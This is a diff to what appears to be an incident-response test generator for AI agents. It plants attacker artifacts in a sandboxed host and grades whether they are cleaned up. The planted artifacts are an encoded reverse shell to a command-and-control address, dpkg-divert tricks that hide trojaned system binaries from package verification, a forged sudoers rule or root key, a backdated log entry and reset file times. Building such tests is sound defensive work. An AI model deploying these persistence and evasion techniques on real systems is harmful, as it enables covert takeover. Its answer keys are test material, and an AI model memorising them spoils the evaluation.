@@ -62,6 +62,13 @@ LOGIN_DEFS = "/etc/login.defs"
 PACKAGED_BINARIES = ["/usr/bin/find", "/usr/bin/xargs", "/usr/bin/tail", "/usr/bin/du", "/usr/bin/cut"]
 PACKAGED_SCRIPTS = ["/usr/bin/savelog", "/usr/bin/ldd", "/usr/sbin/e2scrub_all"]
 HIDING_PLACES = ["/var/lib/dpkg", "/usr/share/misc", "/usr/lib"]
+DIVERSIONS = "/var/lib/dpkg/diversions"
+IMPLANT_LINE = "/dev/shm/implant-line"
+# The item that a forged entry of the change log approves.
+FORGED_SUDOERS = "/etc/sudoers.d/app-reports"
+FORGED_RULE = "app ALL=(root) NOPASSWD: /usr/bin/find /srv/app/reports *"
+READ_COMMANDS = ["/usr/bin/journalctl -u app --since today", "/usr/bin/tail -n 50 /var/log/syslog", "/usr/bin/systemctl status app"]
+VPN_PREFIX = "10.8.0."
 NOLOGIN = ("/usr/sbin/nologin", "/sbin/nologin")
 LOCKED = ("!", "*")
 FIRST_UID = 1100
@@ -103,6 +110,13 @@ def password_hash(rng: random.Random) -> str:
     return f"$6${rng.randbytes(6).hex()}${base64.b64encode(rng.randbytes(64)).decode().replace('+', '.')[:86]}"
 
 
+def decoder(rng: random.Random, command: str) -> str:
+    """A shell snippet that prints `command`, in one of two encodings, so that one search does not find every implant."""
+    if rng.random() < 0.5:
+        return f"echo {base64.b64encode(command.encode()).decode()} | base64 -d"
+    return "printf '%b' '" + "".join(f"\\x{byte:02x}" for byte in command.encode()) + "'"
+
+
 def encoded_write(path: str, content: str) -> str:
     """A command that replaces the content of `path` and keeps its owner and mode."""
     return f"echo {base64.b64encode(content.encode()).decode()} | base64 -d > {path}"
@@ -118,14 +132,20 @@ class Records(Task):
         "that nobody on the team can explain. In the last days several admins changed this host, and the attacker made "
         "a few changes that look like theirs. There is no list of approved items. A change is legitimate only if "
         f"{CHANGE_LOG} has a dated entry for it with a Signed-off-by line; a rejected or pending entry approves nothing. "
+        f"The attacker could write to the change log, but {AUTH_LOG} is intact: an entry counts only if {AUTH_LOG} shows "
+        "its author running a sudo command on the file or the account of the entry in the minute of the entry. "
         "Find each change of the attacker and undo it, and keep every legitimate change as it is. If the attacker "
-        "widened a legitimate item, restore it to exactly what its signed-off entry describes and do not remove it. Restore each file of an installed package "
-        "that the attacker changed to the content of the package. Do not add or delete an account, and lock no account "
+        "widened a legitimate item, restore it to exactly what its signed-off entry describes and do not remove it. "
+        "Restore each file of an installed package that the attacker changed or replaced, and the package database in "
+        "/var/lib/dpkg, to their packaged state. Do not add or delete an account, and lock no account "
         "beyond what its signed-off entry describes. "
         f"{CHANGE_RULE} You have {MAX_STEPS} steps. Then submit the account that the attacker logged in to, for example "
         "`alice`."
     )
-    side_effects = (*SUDO_RULES, SUPPORT_SUDOERS, *CRON_JOBS, ROOT_KEYS, DEPLOY_KEYS, *ACCOUNT_PATHS)
+    side_effects = (*SUDO_RULES, SUPPORT_SUDOERS, FORGED_SUDOERS, *CRON_JOBS, ROOT_KEYS, DEPLOY_KEYS, *ACCOUNT_PATHS,
+                    CHANGE_LOG, DIVERSIONS, f"{DIVERSIONS}-old")
+    # Seeds 0 to 3 cover each variant of the package change and of the forged entry.
+    scoring_seeds = [0, 1, 2, 3]
 
     def generate(self, seed: int) -> Scenario:
         rng = random.Random(seed)
@@ -135,10 +155,15 @@ class Records(Task):
         attacked = set(order[:3] if seed % 2 == 0 else order[3:])
         admins = rng.sample(ADMINS, 3)
         victim = rng.choice(admins)
-        attacker_ip, scanner, home_ip = public_ip(rng), public_ip(rng), public_ip(rng)
+        scanner, home_ip = public_ip(rng), public_ip(rng)
         c2, port = public_ip(rng), rng.choice([443, 4444, 8443, 9001])
-        payload = base64.b64encode(f"bash -i >& /dev/tcp/{c2}/{port} 0>&1".encode()).decode()
-        vpn = {admin: f"10.8.0.{rng.randrange(2, 250)}" for admin in admins}
+        command = f"bash -i >& /dev/tcp/{c2}/{port} 0>&1"
+        payload = base64.b64encode(command.encode()).decode()
+        hexed = "".join(f"\\x{byte:02x}" for byte in command.encode())
+        # Each admin connects from two VPN addresses, and the attacker from a third one in the same range.
+        hosts = iter(rng.sample(range(2, 250), 2 * len(admins) + 1))
+        vpn = {admin: [f"{VPN_PREFIX}{next(hosts)}" for _ in range(2)] for admin in admins}
+        attacker_ip = f"{VPN_PREFIX}{next(hosts)}"
         uids = {name: FIRST_UID + index for index, name in enumerate(["deploy", *admins])}
         service_uid = rng.randrange(990, 999)
         admin_keys = {admin: ssh_key(rng, f"{admin}@laptop-{rng.randrange(10, 99)}") for admin in admins}
@@ -211,6 +236,18 @@ class Records(Task):
                   ("rejected", "too broad"))
         rotate_line = CRON_JOBS["/etc/cron.d/report-rotate"][1].replace(" app ", " root ")
         entry("Run the report rotation as root, because it cannot delete some old reports.", [("Job", rotate_line)], ("pending",))
+        # The attacker's backdated entry, which looks signed off. Its author ran no sudo command on its item at its time:
+        # if seed // 2 is even, the author has no session then, else a session with another command.
+        if seed % 2 == 0:
+            forged = entry("Let the app user remove old reports as root.", [("File", FORGED_SUDOERS), ("Rule", FORGED_RULE)],
+                           approved, True, path=FORGED_SUDOERS, forged=True)
+        else:
+            owner = rng.choice(admins)
+            forged_key = ssh_key(rng, f"{owner}@laptop-{rng.randrange(10, 99)}")
+            forged = entry(f"Add the new laptop key of {owner} for root logins.",
+                           [("File", ROOT_KEYS), ("Key", f"{forged_key[1]} {forged_key[0].split()[2]}")], approved, True,
+                           path=ROOT_KEYS, forged=True)
+        forged["session"] = seed // 2 % 2 == 1
 
         entries.sort(key=lambda item: item["time"])
         number = rng.randrange(3000, 7000)
@@ -222,11 +259,11 @@ class Records(Task):
             return moment + timedelta(seconds=rng.randrange(10, 59))
 
         # The attacker's changes, one or two minutes apart, inside the session of the stolen account.
-        attack_times = iter(attack_start + timedelta(minutes=4 + 2 * index, seconds=rng.randrange(60)) for index in range(6))
+        attack_times = iter(attack_start + timedelta(minutes=4 + 2 * index, seconds=rng.randrange(60)) for index in range(8))
         mtimes: dict[str, datetime] = {}
         # The time at which a legitimate change created each file. An edit in place keeps the time of the directory.
         created: dict[str, datetime] = {}
-        truth = {"victim": victim, "attacked": sorted(attacked), "c2": c2, "indicators": [payload, c2]}
+        truth = {"victim": victim, "attacked": sorted(attacked), "c2": c2, "indicators": [payload, hexed, c2]}
         clean: dict[str, str] = {}
 
         passwd, shadow = "", ""
@@ -291,9 +328,13 @@ class Records(Task):
                 mtimes[path] = mtimes[path] if rng.random() < 0.5 else next(attack_times)
                 mtimes[helper] = mtimes[path]
                 created[helper] = attack_start + timedelta(minutes=3)
-                setup += write_file(helper, f"#!/bin/bash\nbash -c \"$(echo {payload} | base64 -d)\" >/dev/null 2>&1 &\n", mode="755")
+                setup += write_file(helper, f"#!/bin/bash\nbash -c \"$({decoder(rng, command)})\" >/dev/null 2>&1 &\n", mode="755")
                 truth["helper"] = helper
             setup += write_file(path, content)
+        if forged["path"] == FORGED_SUDOERS:
+            setup += write_file(FORGED_SUDOERS, f"# {forged['ticket']}: {forged['summary']}\n{FORGED_RULE}\n", mode="440")
+            # The attacker sets the time of the file to the time of the forged entry.
+            mtimes[FORGED_SUDOERS] = created[FORGED_SUDOERS] = seconds(forged["time"])
 
         attacker_key, _ = ssh_key(rng, "")
         root_lines = [line for line, _ in admin_keys.values()]
@@ -302,6 +343,10 @@ class Records(Task):
         mtimes[ROOT_KEYS] = seconds(max(item["time"] for item in key_entries.values()))
         created[ROOT_KEYS] = min(item["time"] for item in key_entries.values())
         mtimes[DEPLOY_KEYS] = created[DEPLOY_KEYS] = seconds(ci_entry["time"])
+        if forged["path"] == ROOT_KEYS:
+            root_lines.insert(rng.randrange(len(root_lines) + 1), forged_key[0])
+            mtimes[ROOT_KEYS] = max(mtimes[ROOT_KEYS], seconds(forged["time"]))
+            truth["forged_key"] = forged_key[0]
         if "key" in attacked:
             # The key copies the comment of a legitimate key in the same file, so only the fingerprint tells them apart.
             lines = root_lines if targets["key"] == ROOT_KEYS else deploy_lines
@@ -315,27 +360,29 @@ class Records(Task):
         setup += write_file(DEPLOY_KEYS, "".join(f"{line}\n" for line in deploy_lines), owner="deploy", mode="600")
 
         if "package" in attacked:
-            # Seeds 0 to 3 cover both variants: a wrapper around a packaged binary, or a line in a packaged script.
-            if seed // 2 % 2 == 0:
-                target = rng.choice(PACKAGED_BINARIES)
-                hidden = f"{rng.choice(HIDING_PLACES)}/.{target.rsplit('/', 1)[1]}.{rng.randbytes(2).hex()}"
-                wrapper = f"#!/bin/sh\n(echo {payload} | base64 -d | bash) >/dev/null 2>&1 &\nexec {hidden} \"$@\"\n"
-                setup += (f"cp -p {target} {hidden}\n" + write_file(target, wrapper, mode="755")
-                          + f"touch -r {hidden} {target}\n")
-                truth["hidden"] = hidden
-                created[hidden] = attack_start + timedelta(minutes=3)
+            # A local diversion moves the packaged file away, so that dpkg --verify checks the moved original. Seeds 0 to 3
+            # cover both variants: a wrapper in place of a packaged binary, or a packaged script with one more line.
+            binary = seed // 2 % 2 == 0
+            target = rng.choice(PACKAGED_BINARIES if binary else PACKAGED_SCRIPTS)
+            hidden = f"{rng.choice(HIDING_PLACES)}/.{target.rsplit('/', 1)[1]}.{rng.randbytes(2).hex()}"
+            setup += f"dpkg-divert --quiet --rename --divert {hidden} --add {target} 2>/dev/null\n"
+            line = f"({decoder(rng, command)} | bash) >/dev/null 2>&1 &\n"
+            if binary:
+                setup += write_file(target, f"#!/bin/sh\n{line}exec {hidden} \"$@\"\n", mode="755")
             else:
-                target = rng.choice(PACKAGED_SCRIPTS)
-                setup += (f"stamp=$(stat -c %Y {target})\n"
-                          f"sed -i '{rng.randrange(2, 6)}i (echo {payload} | base64 -d | bash) >/dev/null 2>\\&1 \\&' {target}\n"
-                          f"touch -d @$stamp {target}\n")
-            truth["package"] = target
+                setup += (write_file(IMPLANT_LINE, line) + f"sed '{rng.randrange(1, 5)}r {IMPLANT_LINE}' {hidden} > {target}\n"
+                          f"chmod 755 {target}\nrm {IMPLANT_LINE}\n")
+            setup += f"touch -r {hidden} {target}\n"
+            mtimes[DIVERSIONS] = mtimes[f"{DIVERSIONS}-old"] = next(attack_times)
+            created[hidden] = attack_start + timedelta(minutes=3)
+            truth["package"], truth["hidden"] = target, hidden
 
         # The auth.log timeline: a session of the author around each entry, noise, a scanner and the attacker.
         events: list[tuple[datetime, str]] = []
-        home_entry = rng.choice([item for item in entries if item["status"][0] == "signed" and item["author"] != victim])
-        password_entry = rng.choice([item for item in entries if item["status"][0] == "signed" and item["author"] != victim])
-        root_shell_entry = rng.choice([item for item in entries if item["status"][0] == "signed"])
+        genuine = [item for item in entries if item["status"][0] == "signed" and not item.get("forged")]
+        home_entry = rng.choice([item for item in genuine if item["author"] != victim])
+        password_entry = rng.choice([item for item in genuine if item["author"] != victim])
+        root_shell_entry = rng.choice(genuine)
 
         def session(user: str, opened: datetime, closed: datetime, source: str, method: str, commands: list) -> None:
             pid = rng.randrange(1000, 60000)
@@ -348,20 +395,28 @@ class Records(Task):
             events.append((closed, f"sshd[{pid}]: pam_unix(sshd:session): session closed for user {user}"))
 
         for item in entries:
+            if item.get("forged") and not item["session"]:
+                continue
             opened = item["time"] - timedelta(minutes=rng.randrange(3, 15), seconds=rng.randrange(60))
             closed = item["time"] + timedelta(minutes=rng.randrange(5, 40))
+            moment = item["time"] + timedelta(seconds=rng.randrange(0, 9))
             commands = []
-            if item["status"][0] == "signed":
-                command = "/bin/bash" if item is root_shell_entry else item.get("command", f"/usr/bin/vi {item.get('path')}")
-                commands = [(item["time"] + timedelta(seconds=rng.randrange(0, 9)), command)]
-            source = home_ip if item is home_entry else vpn[item["author"]]
+            if item.get("forged"):
+                commands = [(moment, rng.choice(READ_COMMANDS))]
+            elif item["status"][0] == "signed":
+                commands = [(moment, item.get("command", f"/usr/bin/vi {item.get('path')}"))]
+                if item is root_shell_entry:
+                    commands.append((moment + timedelta(seconds=rng.randrange(30, 90)), "/bin/bash"))
+            source = home_ip if item is home_entry else rng.choice(vpn[item["author"]])
             session(item["author"], opened, closed, source, "password" if item is password_entry else "publickey", commands)
         for _ in range(rng.randrange(10, 18)):
             admin = rng.choice(admins)
             hours = (0, 5) if rng.random() < 0.15 else WORK_HOURS
             opened = reserve(admin, lambda: start + timedelta(days=rng.randrange(DAYS), hours=rng.randrange(*hours),
                                                               minutes=rng.randrange(60), seconds=rng.randrange(60)))
-            session(admin, opened, opened + timedelta(minutes=rng.randrange(2, 30)), vpn[admin], "publickey", [])
+            length = timedelta(minutes=rng.randrange(2, 30))
+            reads = [(opened + length / 2, rng.choice(READ_COMMANDS))] if rng.random() < 0.4 else []
+            session(admin, opened, opened + length, rng.choice(vpn[admin]), "publickey", reads)
         session(victim, attack_start, attack_end, attacker_ip, "password",
                 [(attack_start + timedelta(minutes=1, seconds=rng.randrange(60)), "/bin/bash")])
         for day in range(DAYS):
@@ -400,7 +455,7 @@ class Records(Task):
         setup += "".join(f"touch -h -d '{moment:%Y-%m-%d %H:%M:%S}' {path}\n" for path, moment in mtimes.items())
 
         truth |= {
-            "clean": clean, "targets": targets, "service_line": service_line, "payload": payload,
+            "clean": clean, "targets": targets, "service_line": service_line, "forged": forged["path"],
             "sudo_rules": {path: dict(item["fields"])["Rule"] for path, item in sudo_entries.items()},
             "cron_jobs": {path: CRON_JOBS[path][1] for path in CRON_JOBS},
             "admins": admins, "decoy": home_entry["author"], "scripts": [CRON_JOBS[path][2] for path in CRON_JOBS],
@@ -456,9 +511,11 @@ class Records(Task):
         )
         if truth.get("helper"):
             checks[f"removed: {truth['helper']}"] = not active_lines(sandbox.read_file(truth["helper"]))
-        if truth.get("package"):
-            path = truth["package"]
-            current, image = sandbox.file_states([path]), sandbox.file_states([path], image=True)
+        if truth["forged"] == FORGED_SUDOERS:
+            checks[f"removed: {FORGED_SUDOERS}"] = not sudo_rules(sandbox.read_file(FORGED_SUDOERS))
+        packaged = [DIVERSIONS, *([truth["package"]] if truth.get("package") else [])]
+        current, image = sandbox.file_states(packaged), sandbox.file_states(packaged, image=True)
+        for path in packaged:
             checks[f"as packaged: {path}"] = path in current and unchanged(current[path], image.get(path))
         if truth.get("hidden"):
             checks[f"removed: {truth['hidden']}"] = not sandbox.exists(truth["hidden"])
@@ -490,13 +547,14 @@ class Records(Task):
             commands["account"] = f"usermod -s /usr/sbin/nologin {SERVICE} && usermod -L {SERVICE}"
         if "package" in truth["attacked"]:
             path = truth["package"]
-            commands["package"] = (f"mv {truth['hidden']} {path}" if truth.get("hidden")
-                                   else f"sed -i '\\#{truth['payload']}#d' {path}")
+            commands["package"] = f"rm {path} && dpkg-divert --rename --remove {path}"
+        commands["forged"] = (f"rm {FORGED_SUDOERS}" if truth["forged"] == FORGED_SUDOERS
+                              else f"sed -i '\\#{truth['forged_key'].split()[1]}#d' {ROOT_KEYS}")
         return commands
 
     def oracle(self, scenario):
         return [
-            shell(f"cat {CHANGE_LOG}; grep -v '^missing' <(dpkg --verify)"),
+            shell(f"cat {CHANGE_LOG}; grep -E 'Accepted|sudo:' {AUTH_LOG}; dpkg-divert --list"),
             *(shell(command) for command in self.fixes(scenario).values()),
             submit(scenario.truth["victim"]),
         ]
@@ -526,7 +584,27 @@ class Records(Task):
                 elif current and ": " in line:
                     name, value = line.strip().split(": ", 1)
                     current["fields"].append((name, value))
-            approved = [entry for entry in entries if any(name == "Signed-off-by" for name, _ in entry["fields"])]
+            # The sudo commands and SSH sessions of auth.log, which the attacker could not change.
+            sessions, commands_run = {}, []
+            for line in lines(f"grep -E 'sshd\\[[0-9]+\\]: pam_unix\\(sshd:session\\)|sudo: ' {AUTH_LOG}"):
+                moment = datetime.strptime(f"{YEAR} {line[:15]}", "%Y %b %d %H:%M:%S")
+                opened = re.search(r"sshd\[(\d+)\]: .*session opened for user (\w+)", line)
+                closed = re.search(r"sshd\[(\d+)\]: .*session closed", line)
+                if opened:
+                    sessions[opened[1]] = [opened[2], moment, None]
+                elif closed and closed[1] in sessions:
+                    sessions[closed[1]][2] = moment
+                elif "COMMAND=" in line:
+                    commands_run.append((line.split("sudo:", 1)[1].split(":")[0].strip(), moment, line.split("COMMAND=", 1)[1]))
+
+            def genuine(entry: dict) -> bool:
+                fields = dict(entry["fields"])
+                item = fields.get("File") or fields.get("Account", "").split(":")[0]
+                return any(who == entry["author"] and moment.replace(second=0) == entry["time"] and item in command.split()
+                           for who, moment, command in commands_run)
+
+            signed = [entry for entry in entries if any(name == "Signed-off-by" for name, _ in entry["fields"])]
+            approved = [entry for entry in signed if genuine(entry)]
             wanted: dict[str, dict[str, list[str]]] = {}
             for entry in approved:
                 fields = dict(entry["fields"])
@@ -566,37 +644,18 @@ class Records(Task):
                     password = shadow.split(":")[1]
                     if "locked" in note and not password.startswith(LOCKED):
                         commands.append(f"usermod -L {name}")
-            for line in lines("dpkg --verify | grep -v '^missing'"):
-                parts = line.split()
-                if len(parts) != 2 or parts[0][2] != "5":
-                    continue
-                path = parts[1]
-                found = output(f"grep -h ' {path.lstrip('/')}$' /var/lib/dpkg/info/*.md5sums; grep -a -o -m1 'exec /[^ ]*' {path}")
-                checksum, target = found.split()[0], re.search(r"exec (/\S+)", found)
-                if target and output(f"md5sum {target[1]}").split()[0] == checksum:
-                    commands.append(f"cp {target[1]} {path}")
-                    continue
-                search = ("import hashlib,sys;lines=open(sys.argv[1],'rb').readlines();"
-                          "print(*[i+1 for i in range(len(lines)) if hashlib.md5(b''.join(lines[:i]+lines[i+1:])).hexdigest()==sys.argv[2]])")
-                found = output(f"python3 -c \"{search}\" {path} {checksum}").split()
-                if len(found) == 1:
-                    commands.append(f"sed -i '{found[0]}d' {path}")
+            # A forged entry for a file that no genuine entry names: the attacker created that file.
+            forged = {dict(entry["fields"]).get("File") for entry in signed if entry not in approved} - set(wanted) - {None}
+            commands += [f"rm -f {path}" for path in sorted(forged)]
+            # The change log approves no diversion, so each local diversion hides an attacker file.
+            for line in lines("dpkg-divert --list | grep '^local diversion of'"):
+                path = line.split()[3]
+                commands.append(f"rm -f {path} && dpkg-divert --rename --remove {path}")
             if commands:
                 run("; ".join(commands))
 
-            # The account: a root shell in an SSH session without a signed-off entry of that user.
-            sessions, shells = {}, []
-            log = lines(f"grep -E 'sshd\\[[0-9]+\\]: pam_unix\\(sshd:session\\)|sudo: ' {AUTH_LOG}")
-            for line in log:
-                moment = datetime.strptime(f"{YEAR} {line[:15]}", "%Y %b %d %H:%M:%S")
-                opened = re.search(r"sshd\[(\d+)\]: .*session opened for user (\w+)", line)
-                closed = re.search(r"sshd\[(\d+)\]: .*session closed", line)
-                if opened:
-                    sessions[opened[1]] = [opened[2], moment, None]
-                elif closed and closed[1] in sessions:
-                    sessions[closed[1]][2] = moment
-                elif "COMMAND=/bin/bash" in line:
-                    shells.append((line.split("sudo:", 1)[1].split(":")[0].strip(), moment))
+            # The account: a root shell in an SSH session without a genuine signed-off entry of that user.
+            shells = [(who, moment) for who, moment, command in commands_run if command == "/bin/bash"]
             suspects = {
                 user for user, opened, closed in sessions.values()
                 if any(who == user and opened <= moment <= closed for who, moment in shells)
@@ -615,7 +674,7 @@ class Records(Task):
         sweep += [f"rm -f {truth['helper']}"] if truth.get("helper") else []
         sweep += [f"sed -i '/ {truth['attacker_key'].split()[2]}$/d' {truth['targets']['key']}"] if "key" in fixes else []
         sweep += [f"userdel {SERVICE}"] if "account" in fixes else []
-        sweep += [fixes["package"]] if "package" in fixes else []
+        sweep += [f"rm -f {truth['hidden']}"] if "package" in fixes else []
         policies = {
             "no_action": [answer],
             "guess_all_admins": [*repaired, submit(" ".join(truth["admins"]))],
@@ -632,11 +691,18 @@ class Records(Task):
         # A clean-up that misses one mechanism.
         for mechanism in fixes:
             policies[f"miss_{mechanism}"] = [investigate, *(shell(command) for name, command in fixes.items() if name != mechanism), answer]
-        if truth.get("hidden"):
-            policies["keep_hidden_copy"] = [
-                investigate, *(shell(command) for name, command in fixes.items() if name != "package"),
-                shell(f"cp {truth['hidden']} {truth['package']}"), answer,
-            ]
+        # The quick clean-up that trusts each signed entry and finds a changed package file only with dpkg --verify.
+        policies["trust_log_and_dpkg_verify"] = [
+            investigate, *(shell(command) for name, command in fixes.items() if name not in ("forged", "package")), answer,
+        ]
+        if "package" in fixes:
+            path, hidden = truth["package"], truth["hidden"]
+            without = [investigate, *(shell(command) for name, command in fixes.items() if name != "package")]
+            policies |= {
+                "keep_hidden_copy": [*without, shell(f"cp {hidden} {path} && dpkg-divert --no-rename --remove {path}"), answer],
+                "keep_diversion": [*without, shell(f"mv -f {hidden} {path}"), answer],
+                "remove_without_rename": [*without, shell(f"rm {path} && dpkg-divert --no-rename --remove {path}"), answer],
+            }
         if "sudo" in fixes:
             policies["remove_widened_rule"] = [*repaired, shell(f"rm -f {truth['targets']['sudo']}"), answer]
         if truth.get("cron_user_changed"):
@@ -670,8 +736,15 @@ class Records(Task):
             edits["key"] = f"vi -es -c 'g#{truth['attacker_key'].split()[1]}#d' -c wq {truth['targets']['key']}"
         if "account" in fixes:
             edits["account"] = f"chsh -s /usr/sbin/nologin {SERVICE} && passwd -l {SERVICE}"
-        if "package" in fixes and truth.get("hidden"):
-            edits["package"] = f"cp {truth['hidden']} {truth['package']} && rm {truth['hidden']}"
+        if "package" in fixes:
+            path, hidden = truth["package"], truth["hidden"]
+            edits["package"] = f"mv -f {hidden} {path} && dpkg-divert --no-rename --remove {path}"
+            alternatives["edit_diversions_by_hand"] = [
+                *(shell(command) for name, command in fixes.items() if name != "package"),
+                shell(f"mv -f {hidden} {path} && sed -i '\\#^{path}$#,+2d' {DIVERSIONS}"), answer,
+            ]
+        edits["forged"] = (f"sed -i 's/^app /# disabled by IR: &/' {FORGED_SUDOERS}" if truth["forged"] == FORGED_SUDOERS
+                           else f"vi -es -c 'g#{truth['forged_key'].split()[1]}#d' -c wq {ROOT_KEYS}")
         alternatives["other_tools"] = [*(shell(command) for command in edits.values()), answer]
         alternatives["reset_stolen_password"] = [
             *(shell(command) for command in fixes.values()), shell(f"echo '{truth['victim']}:Reset-after-incident-1' | chpasswd"), answer,
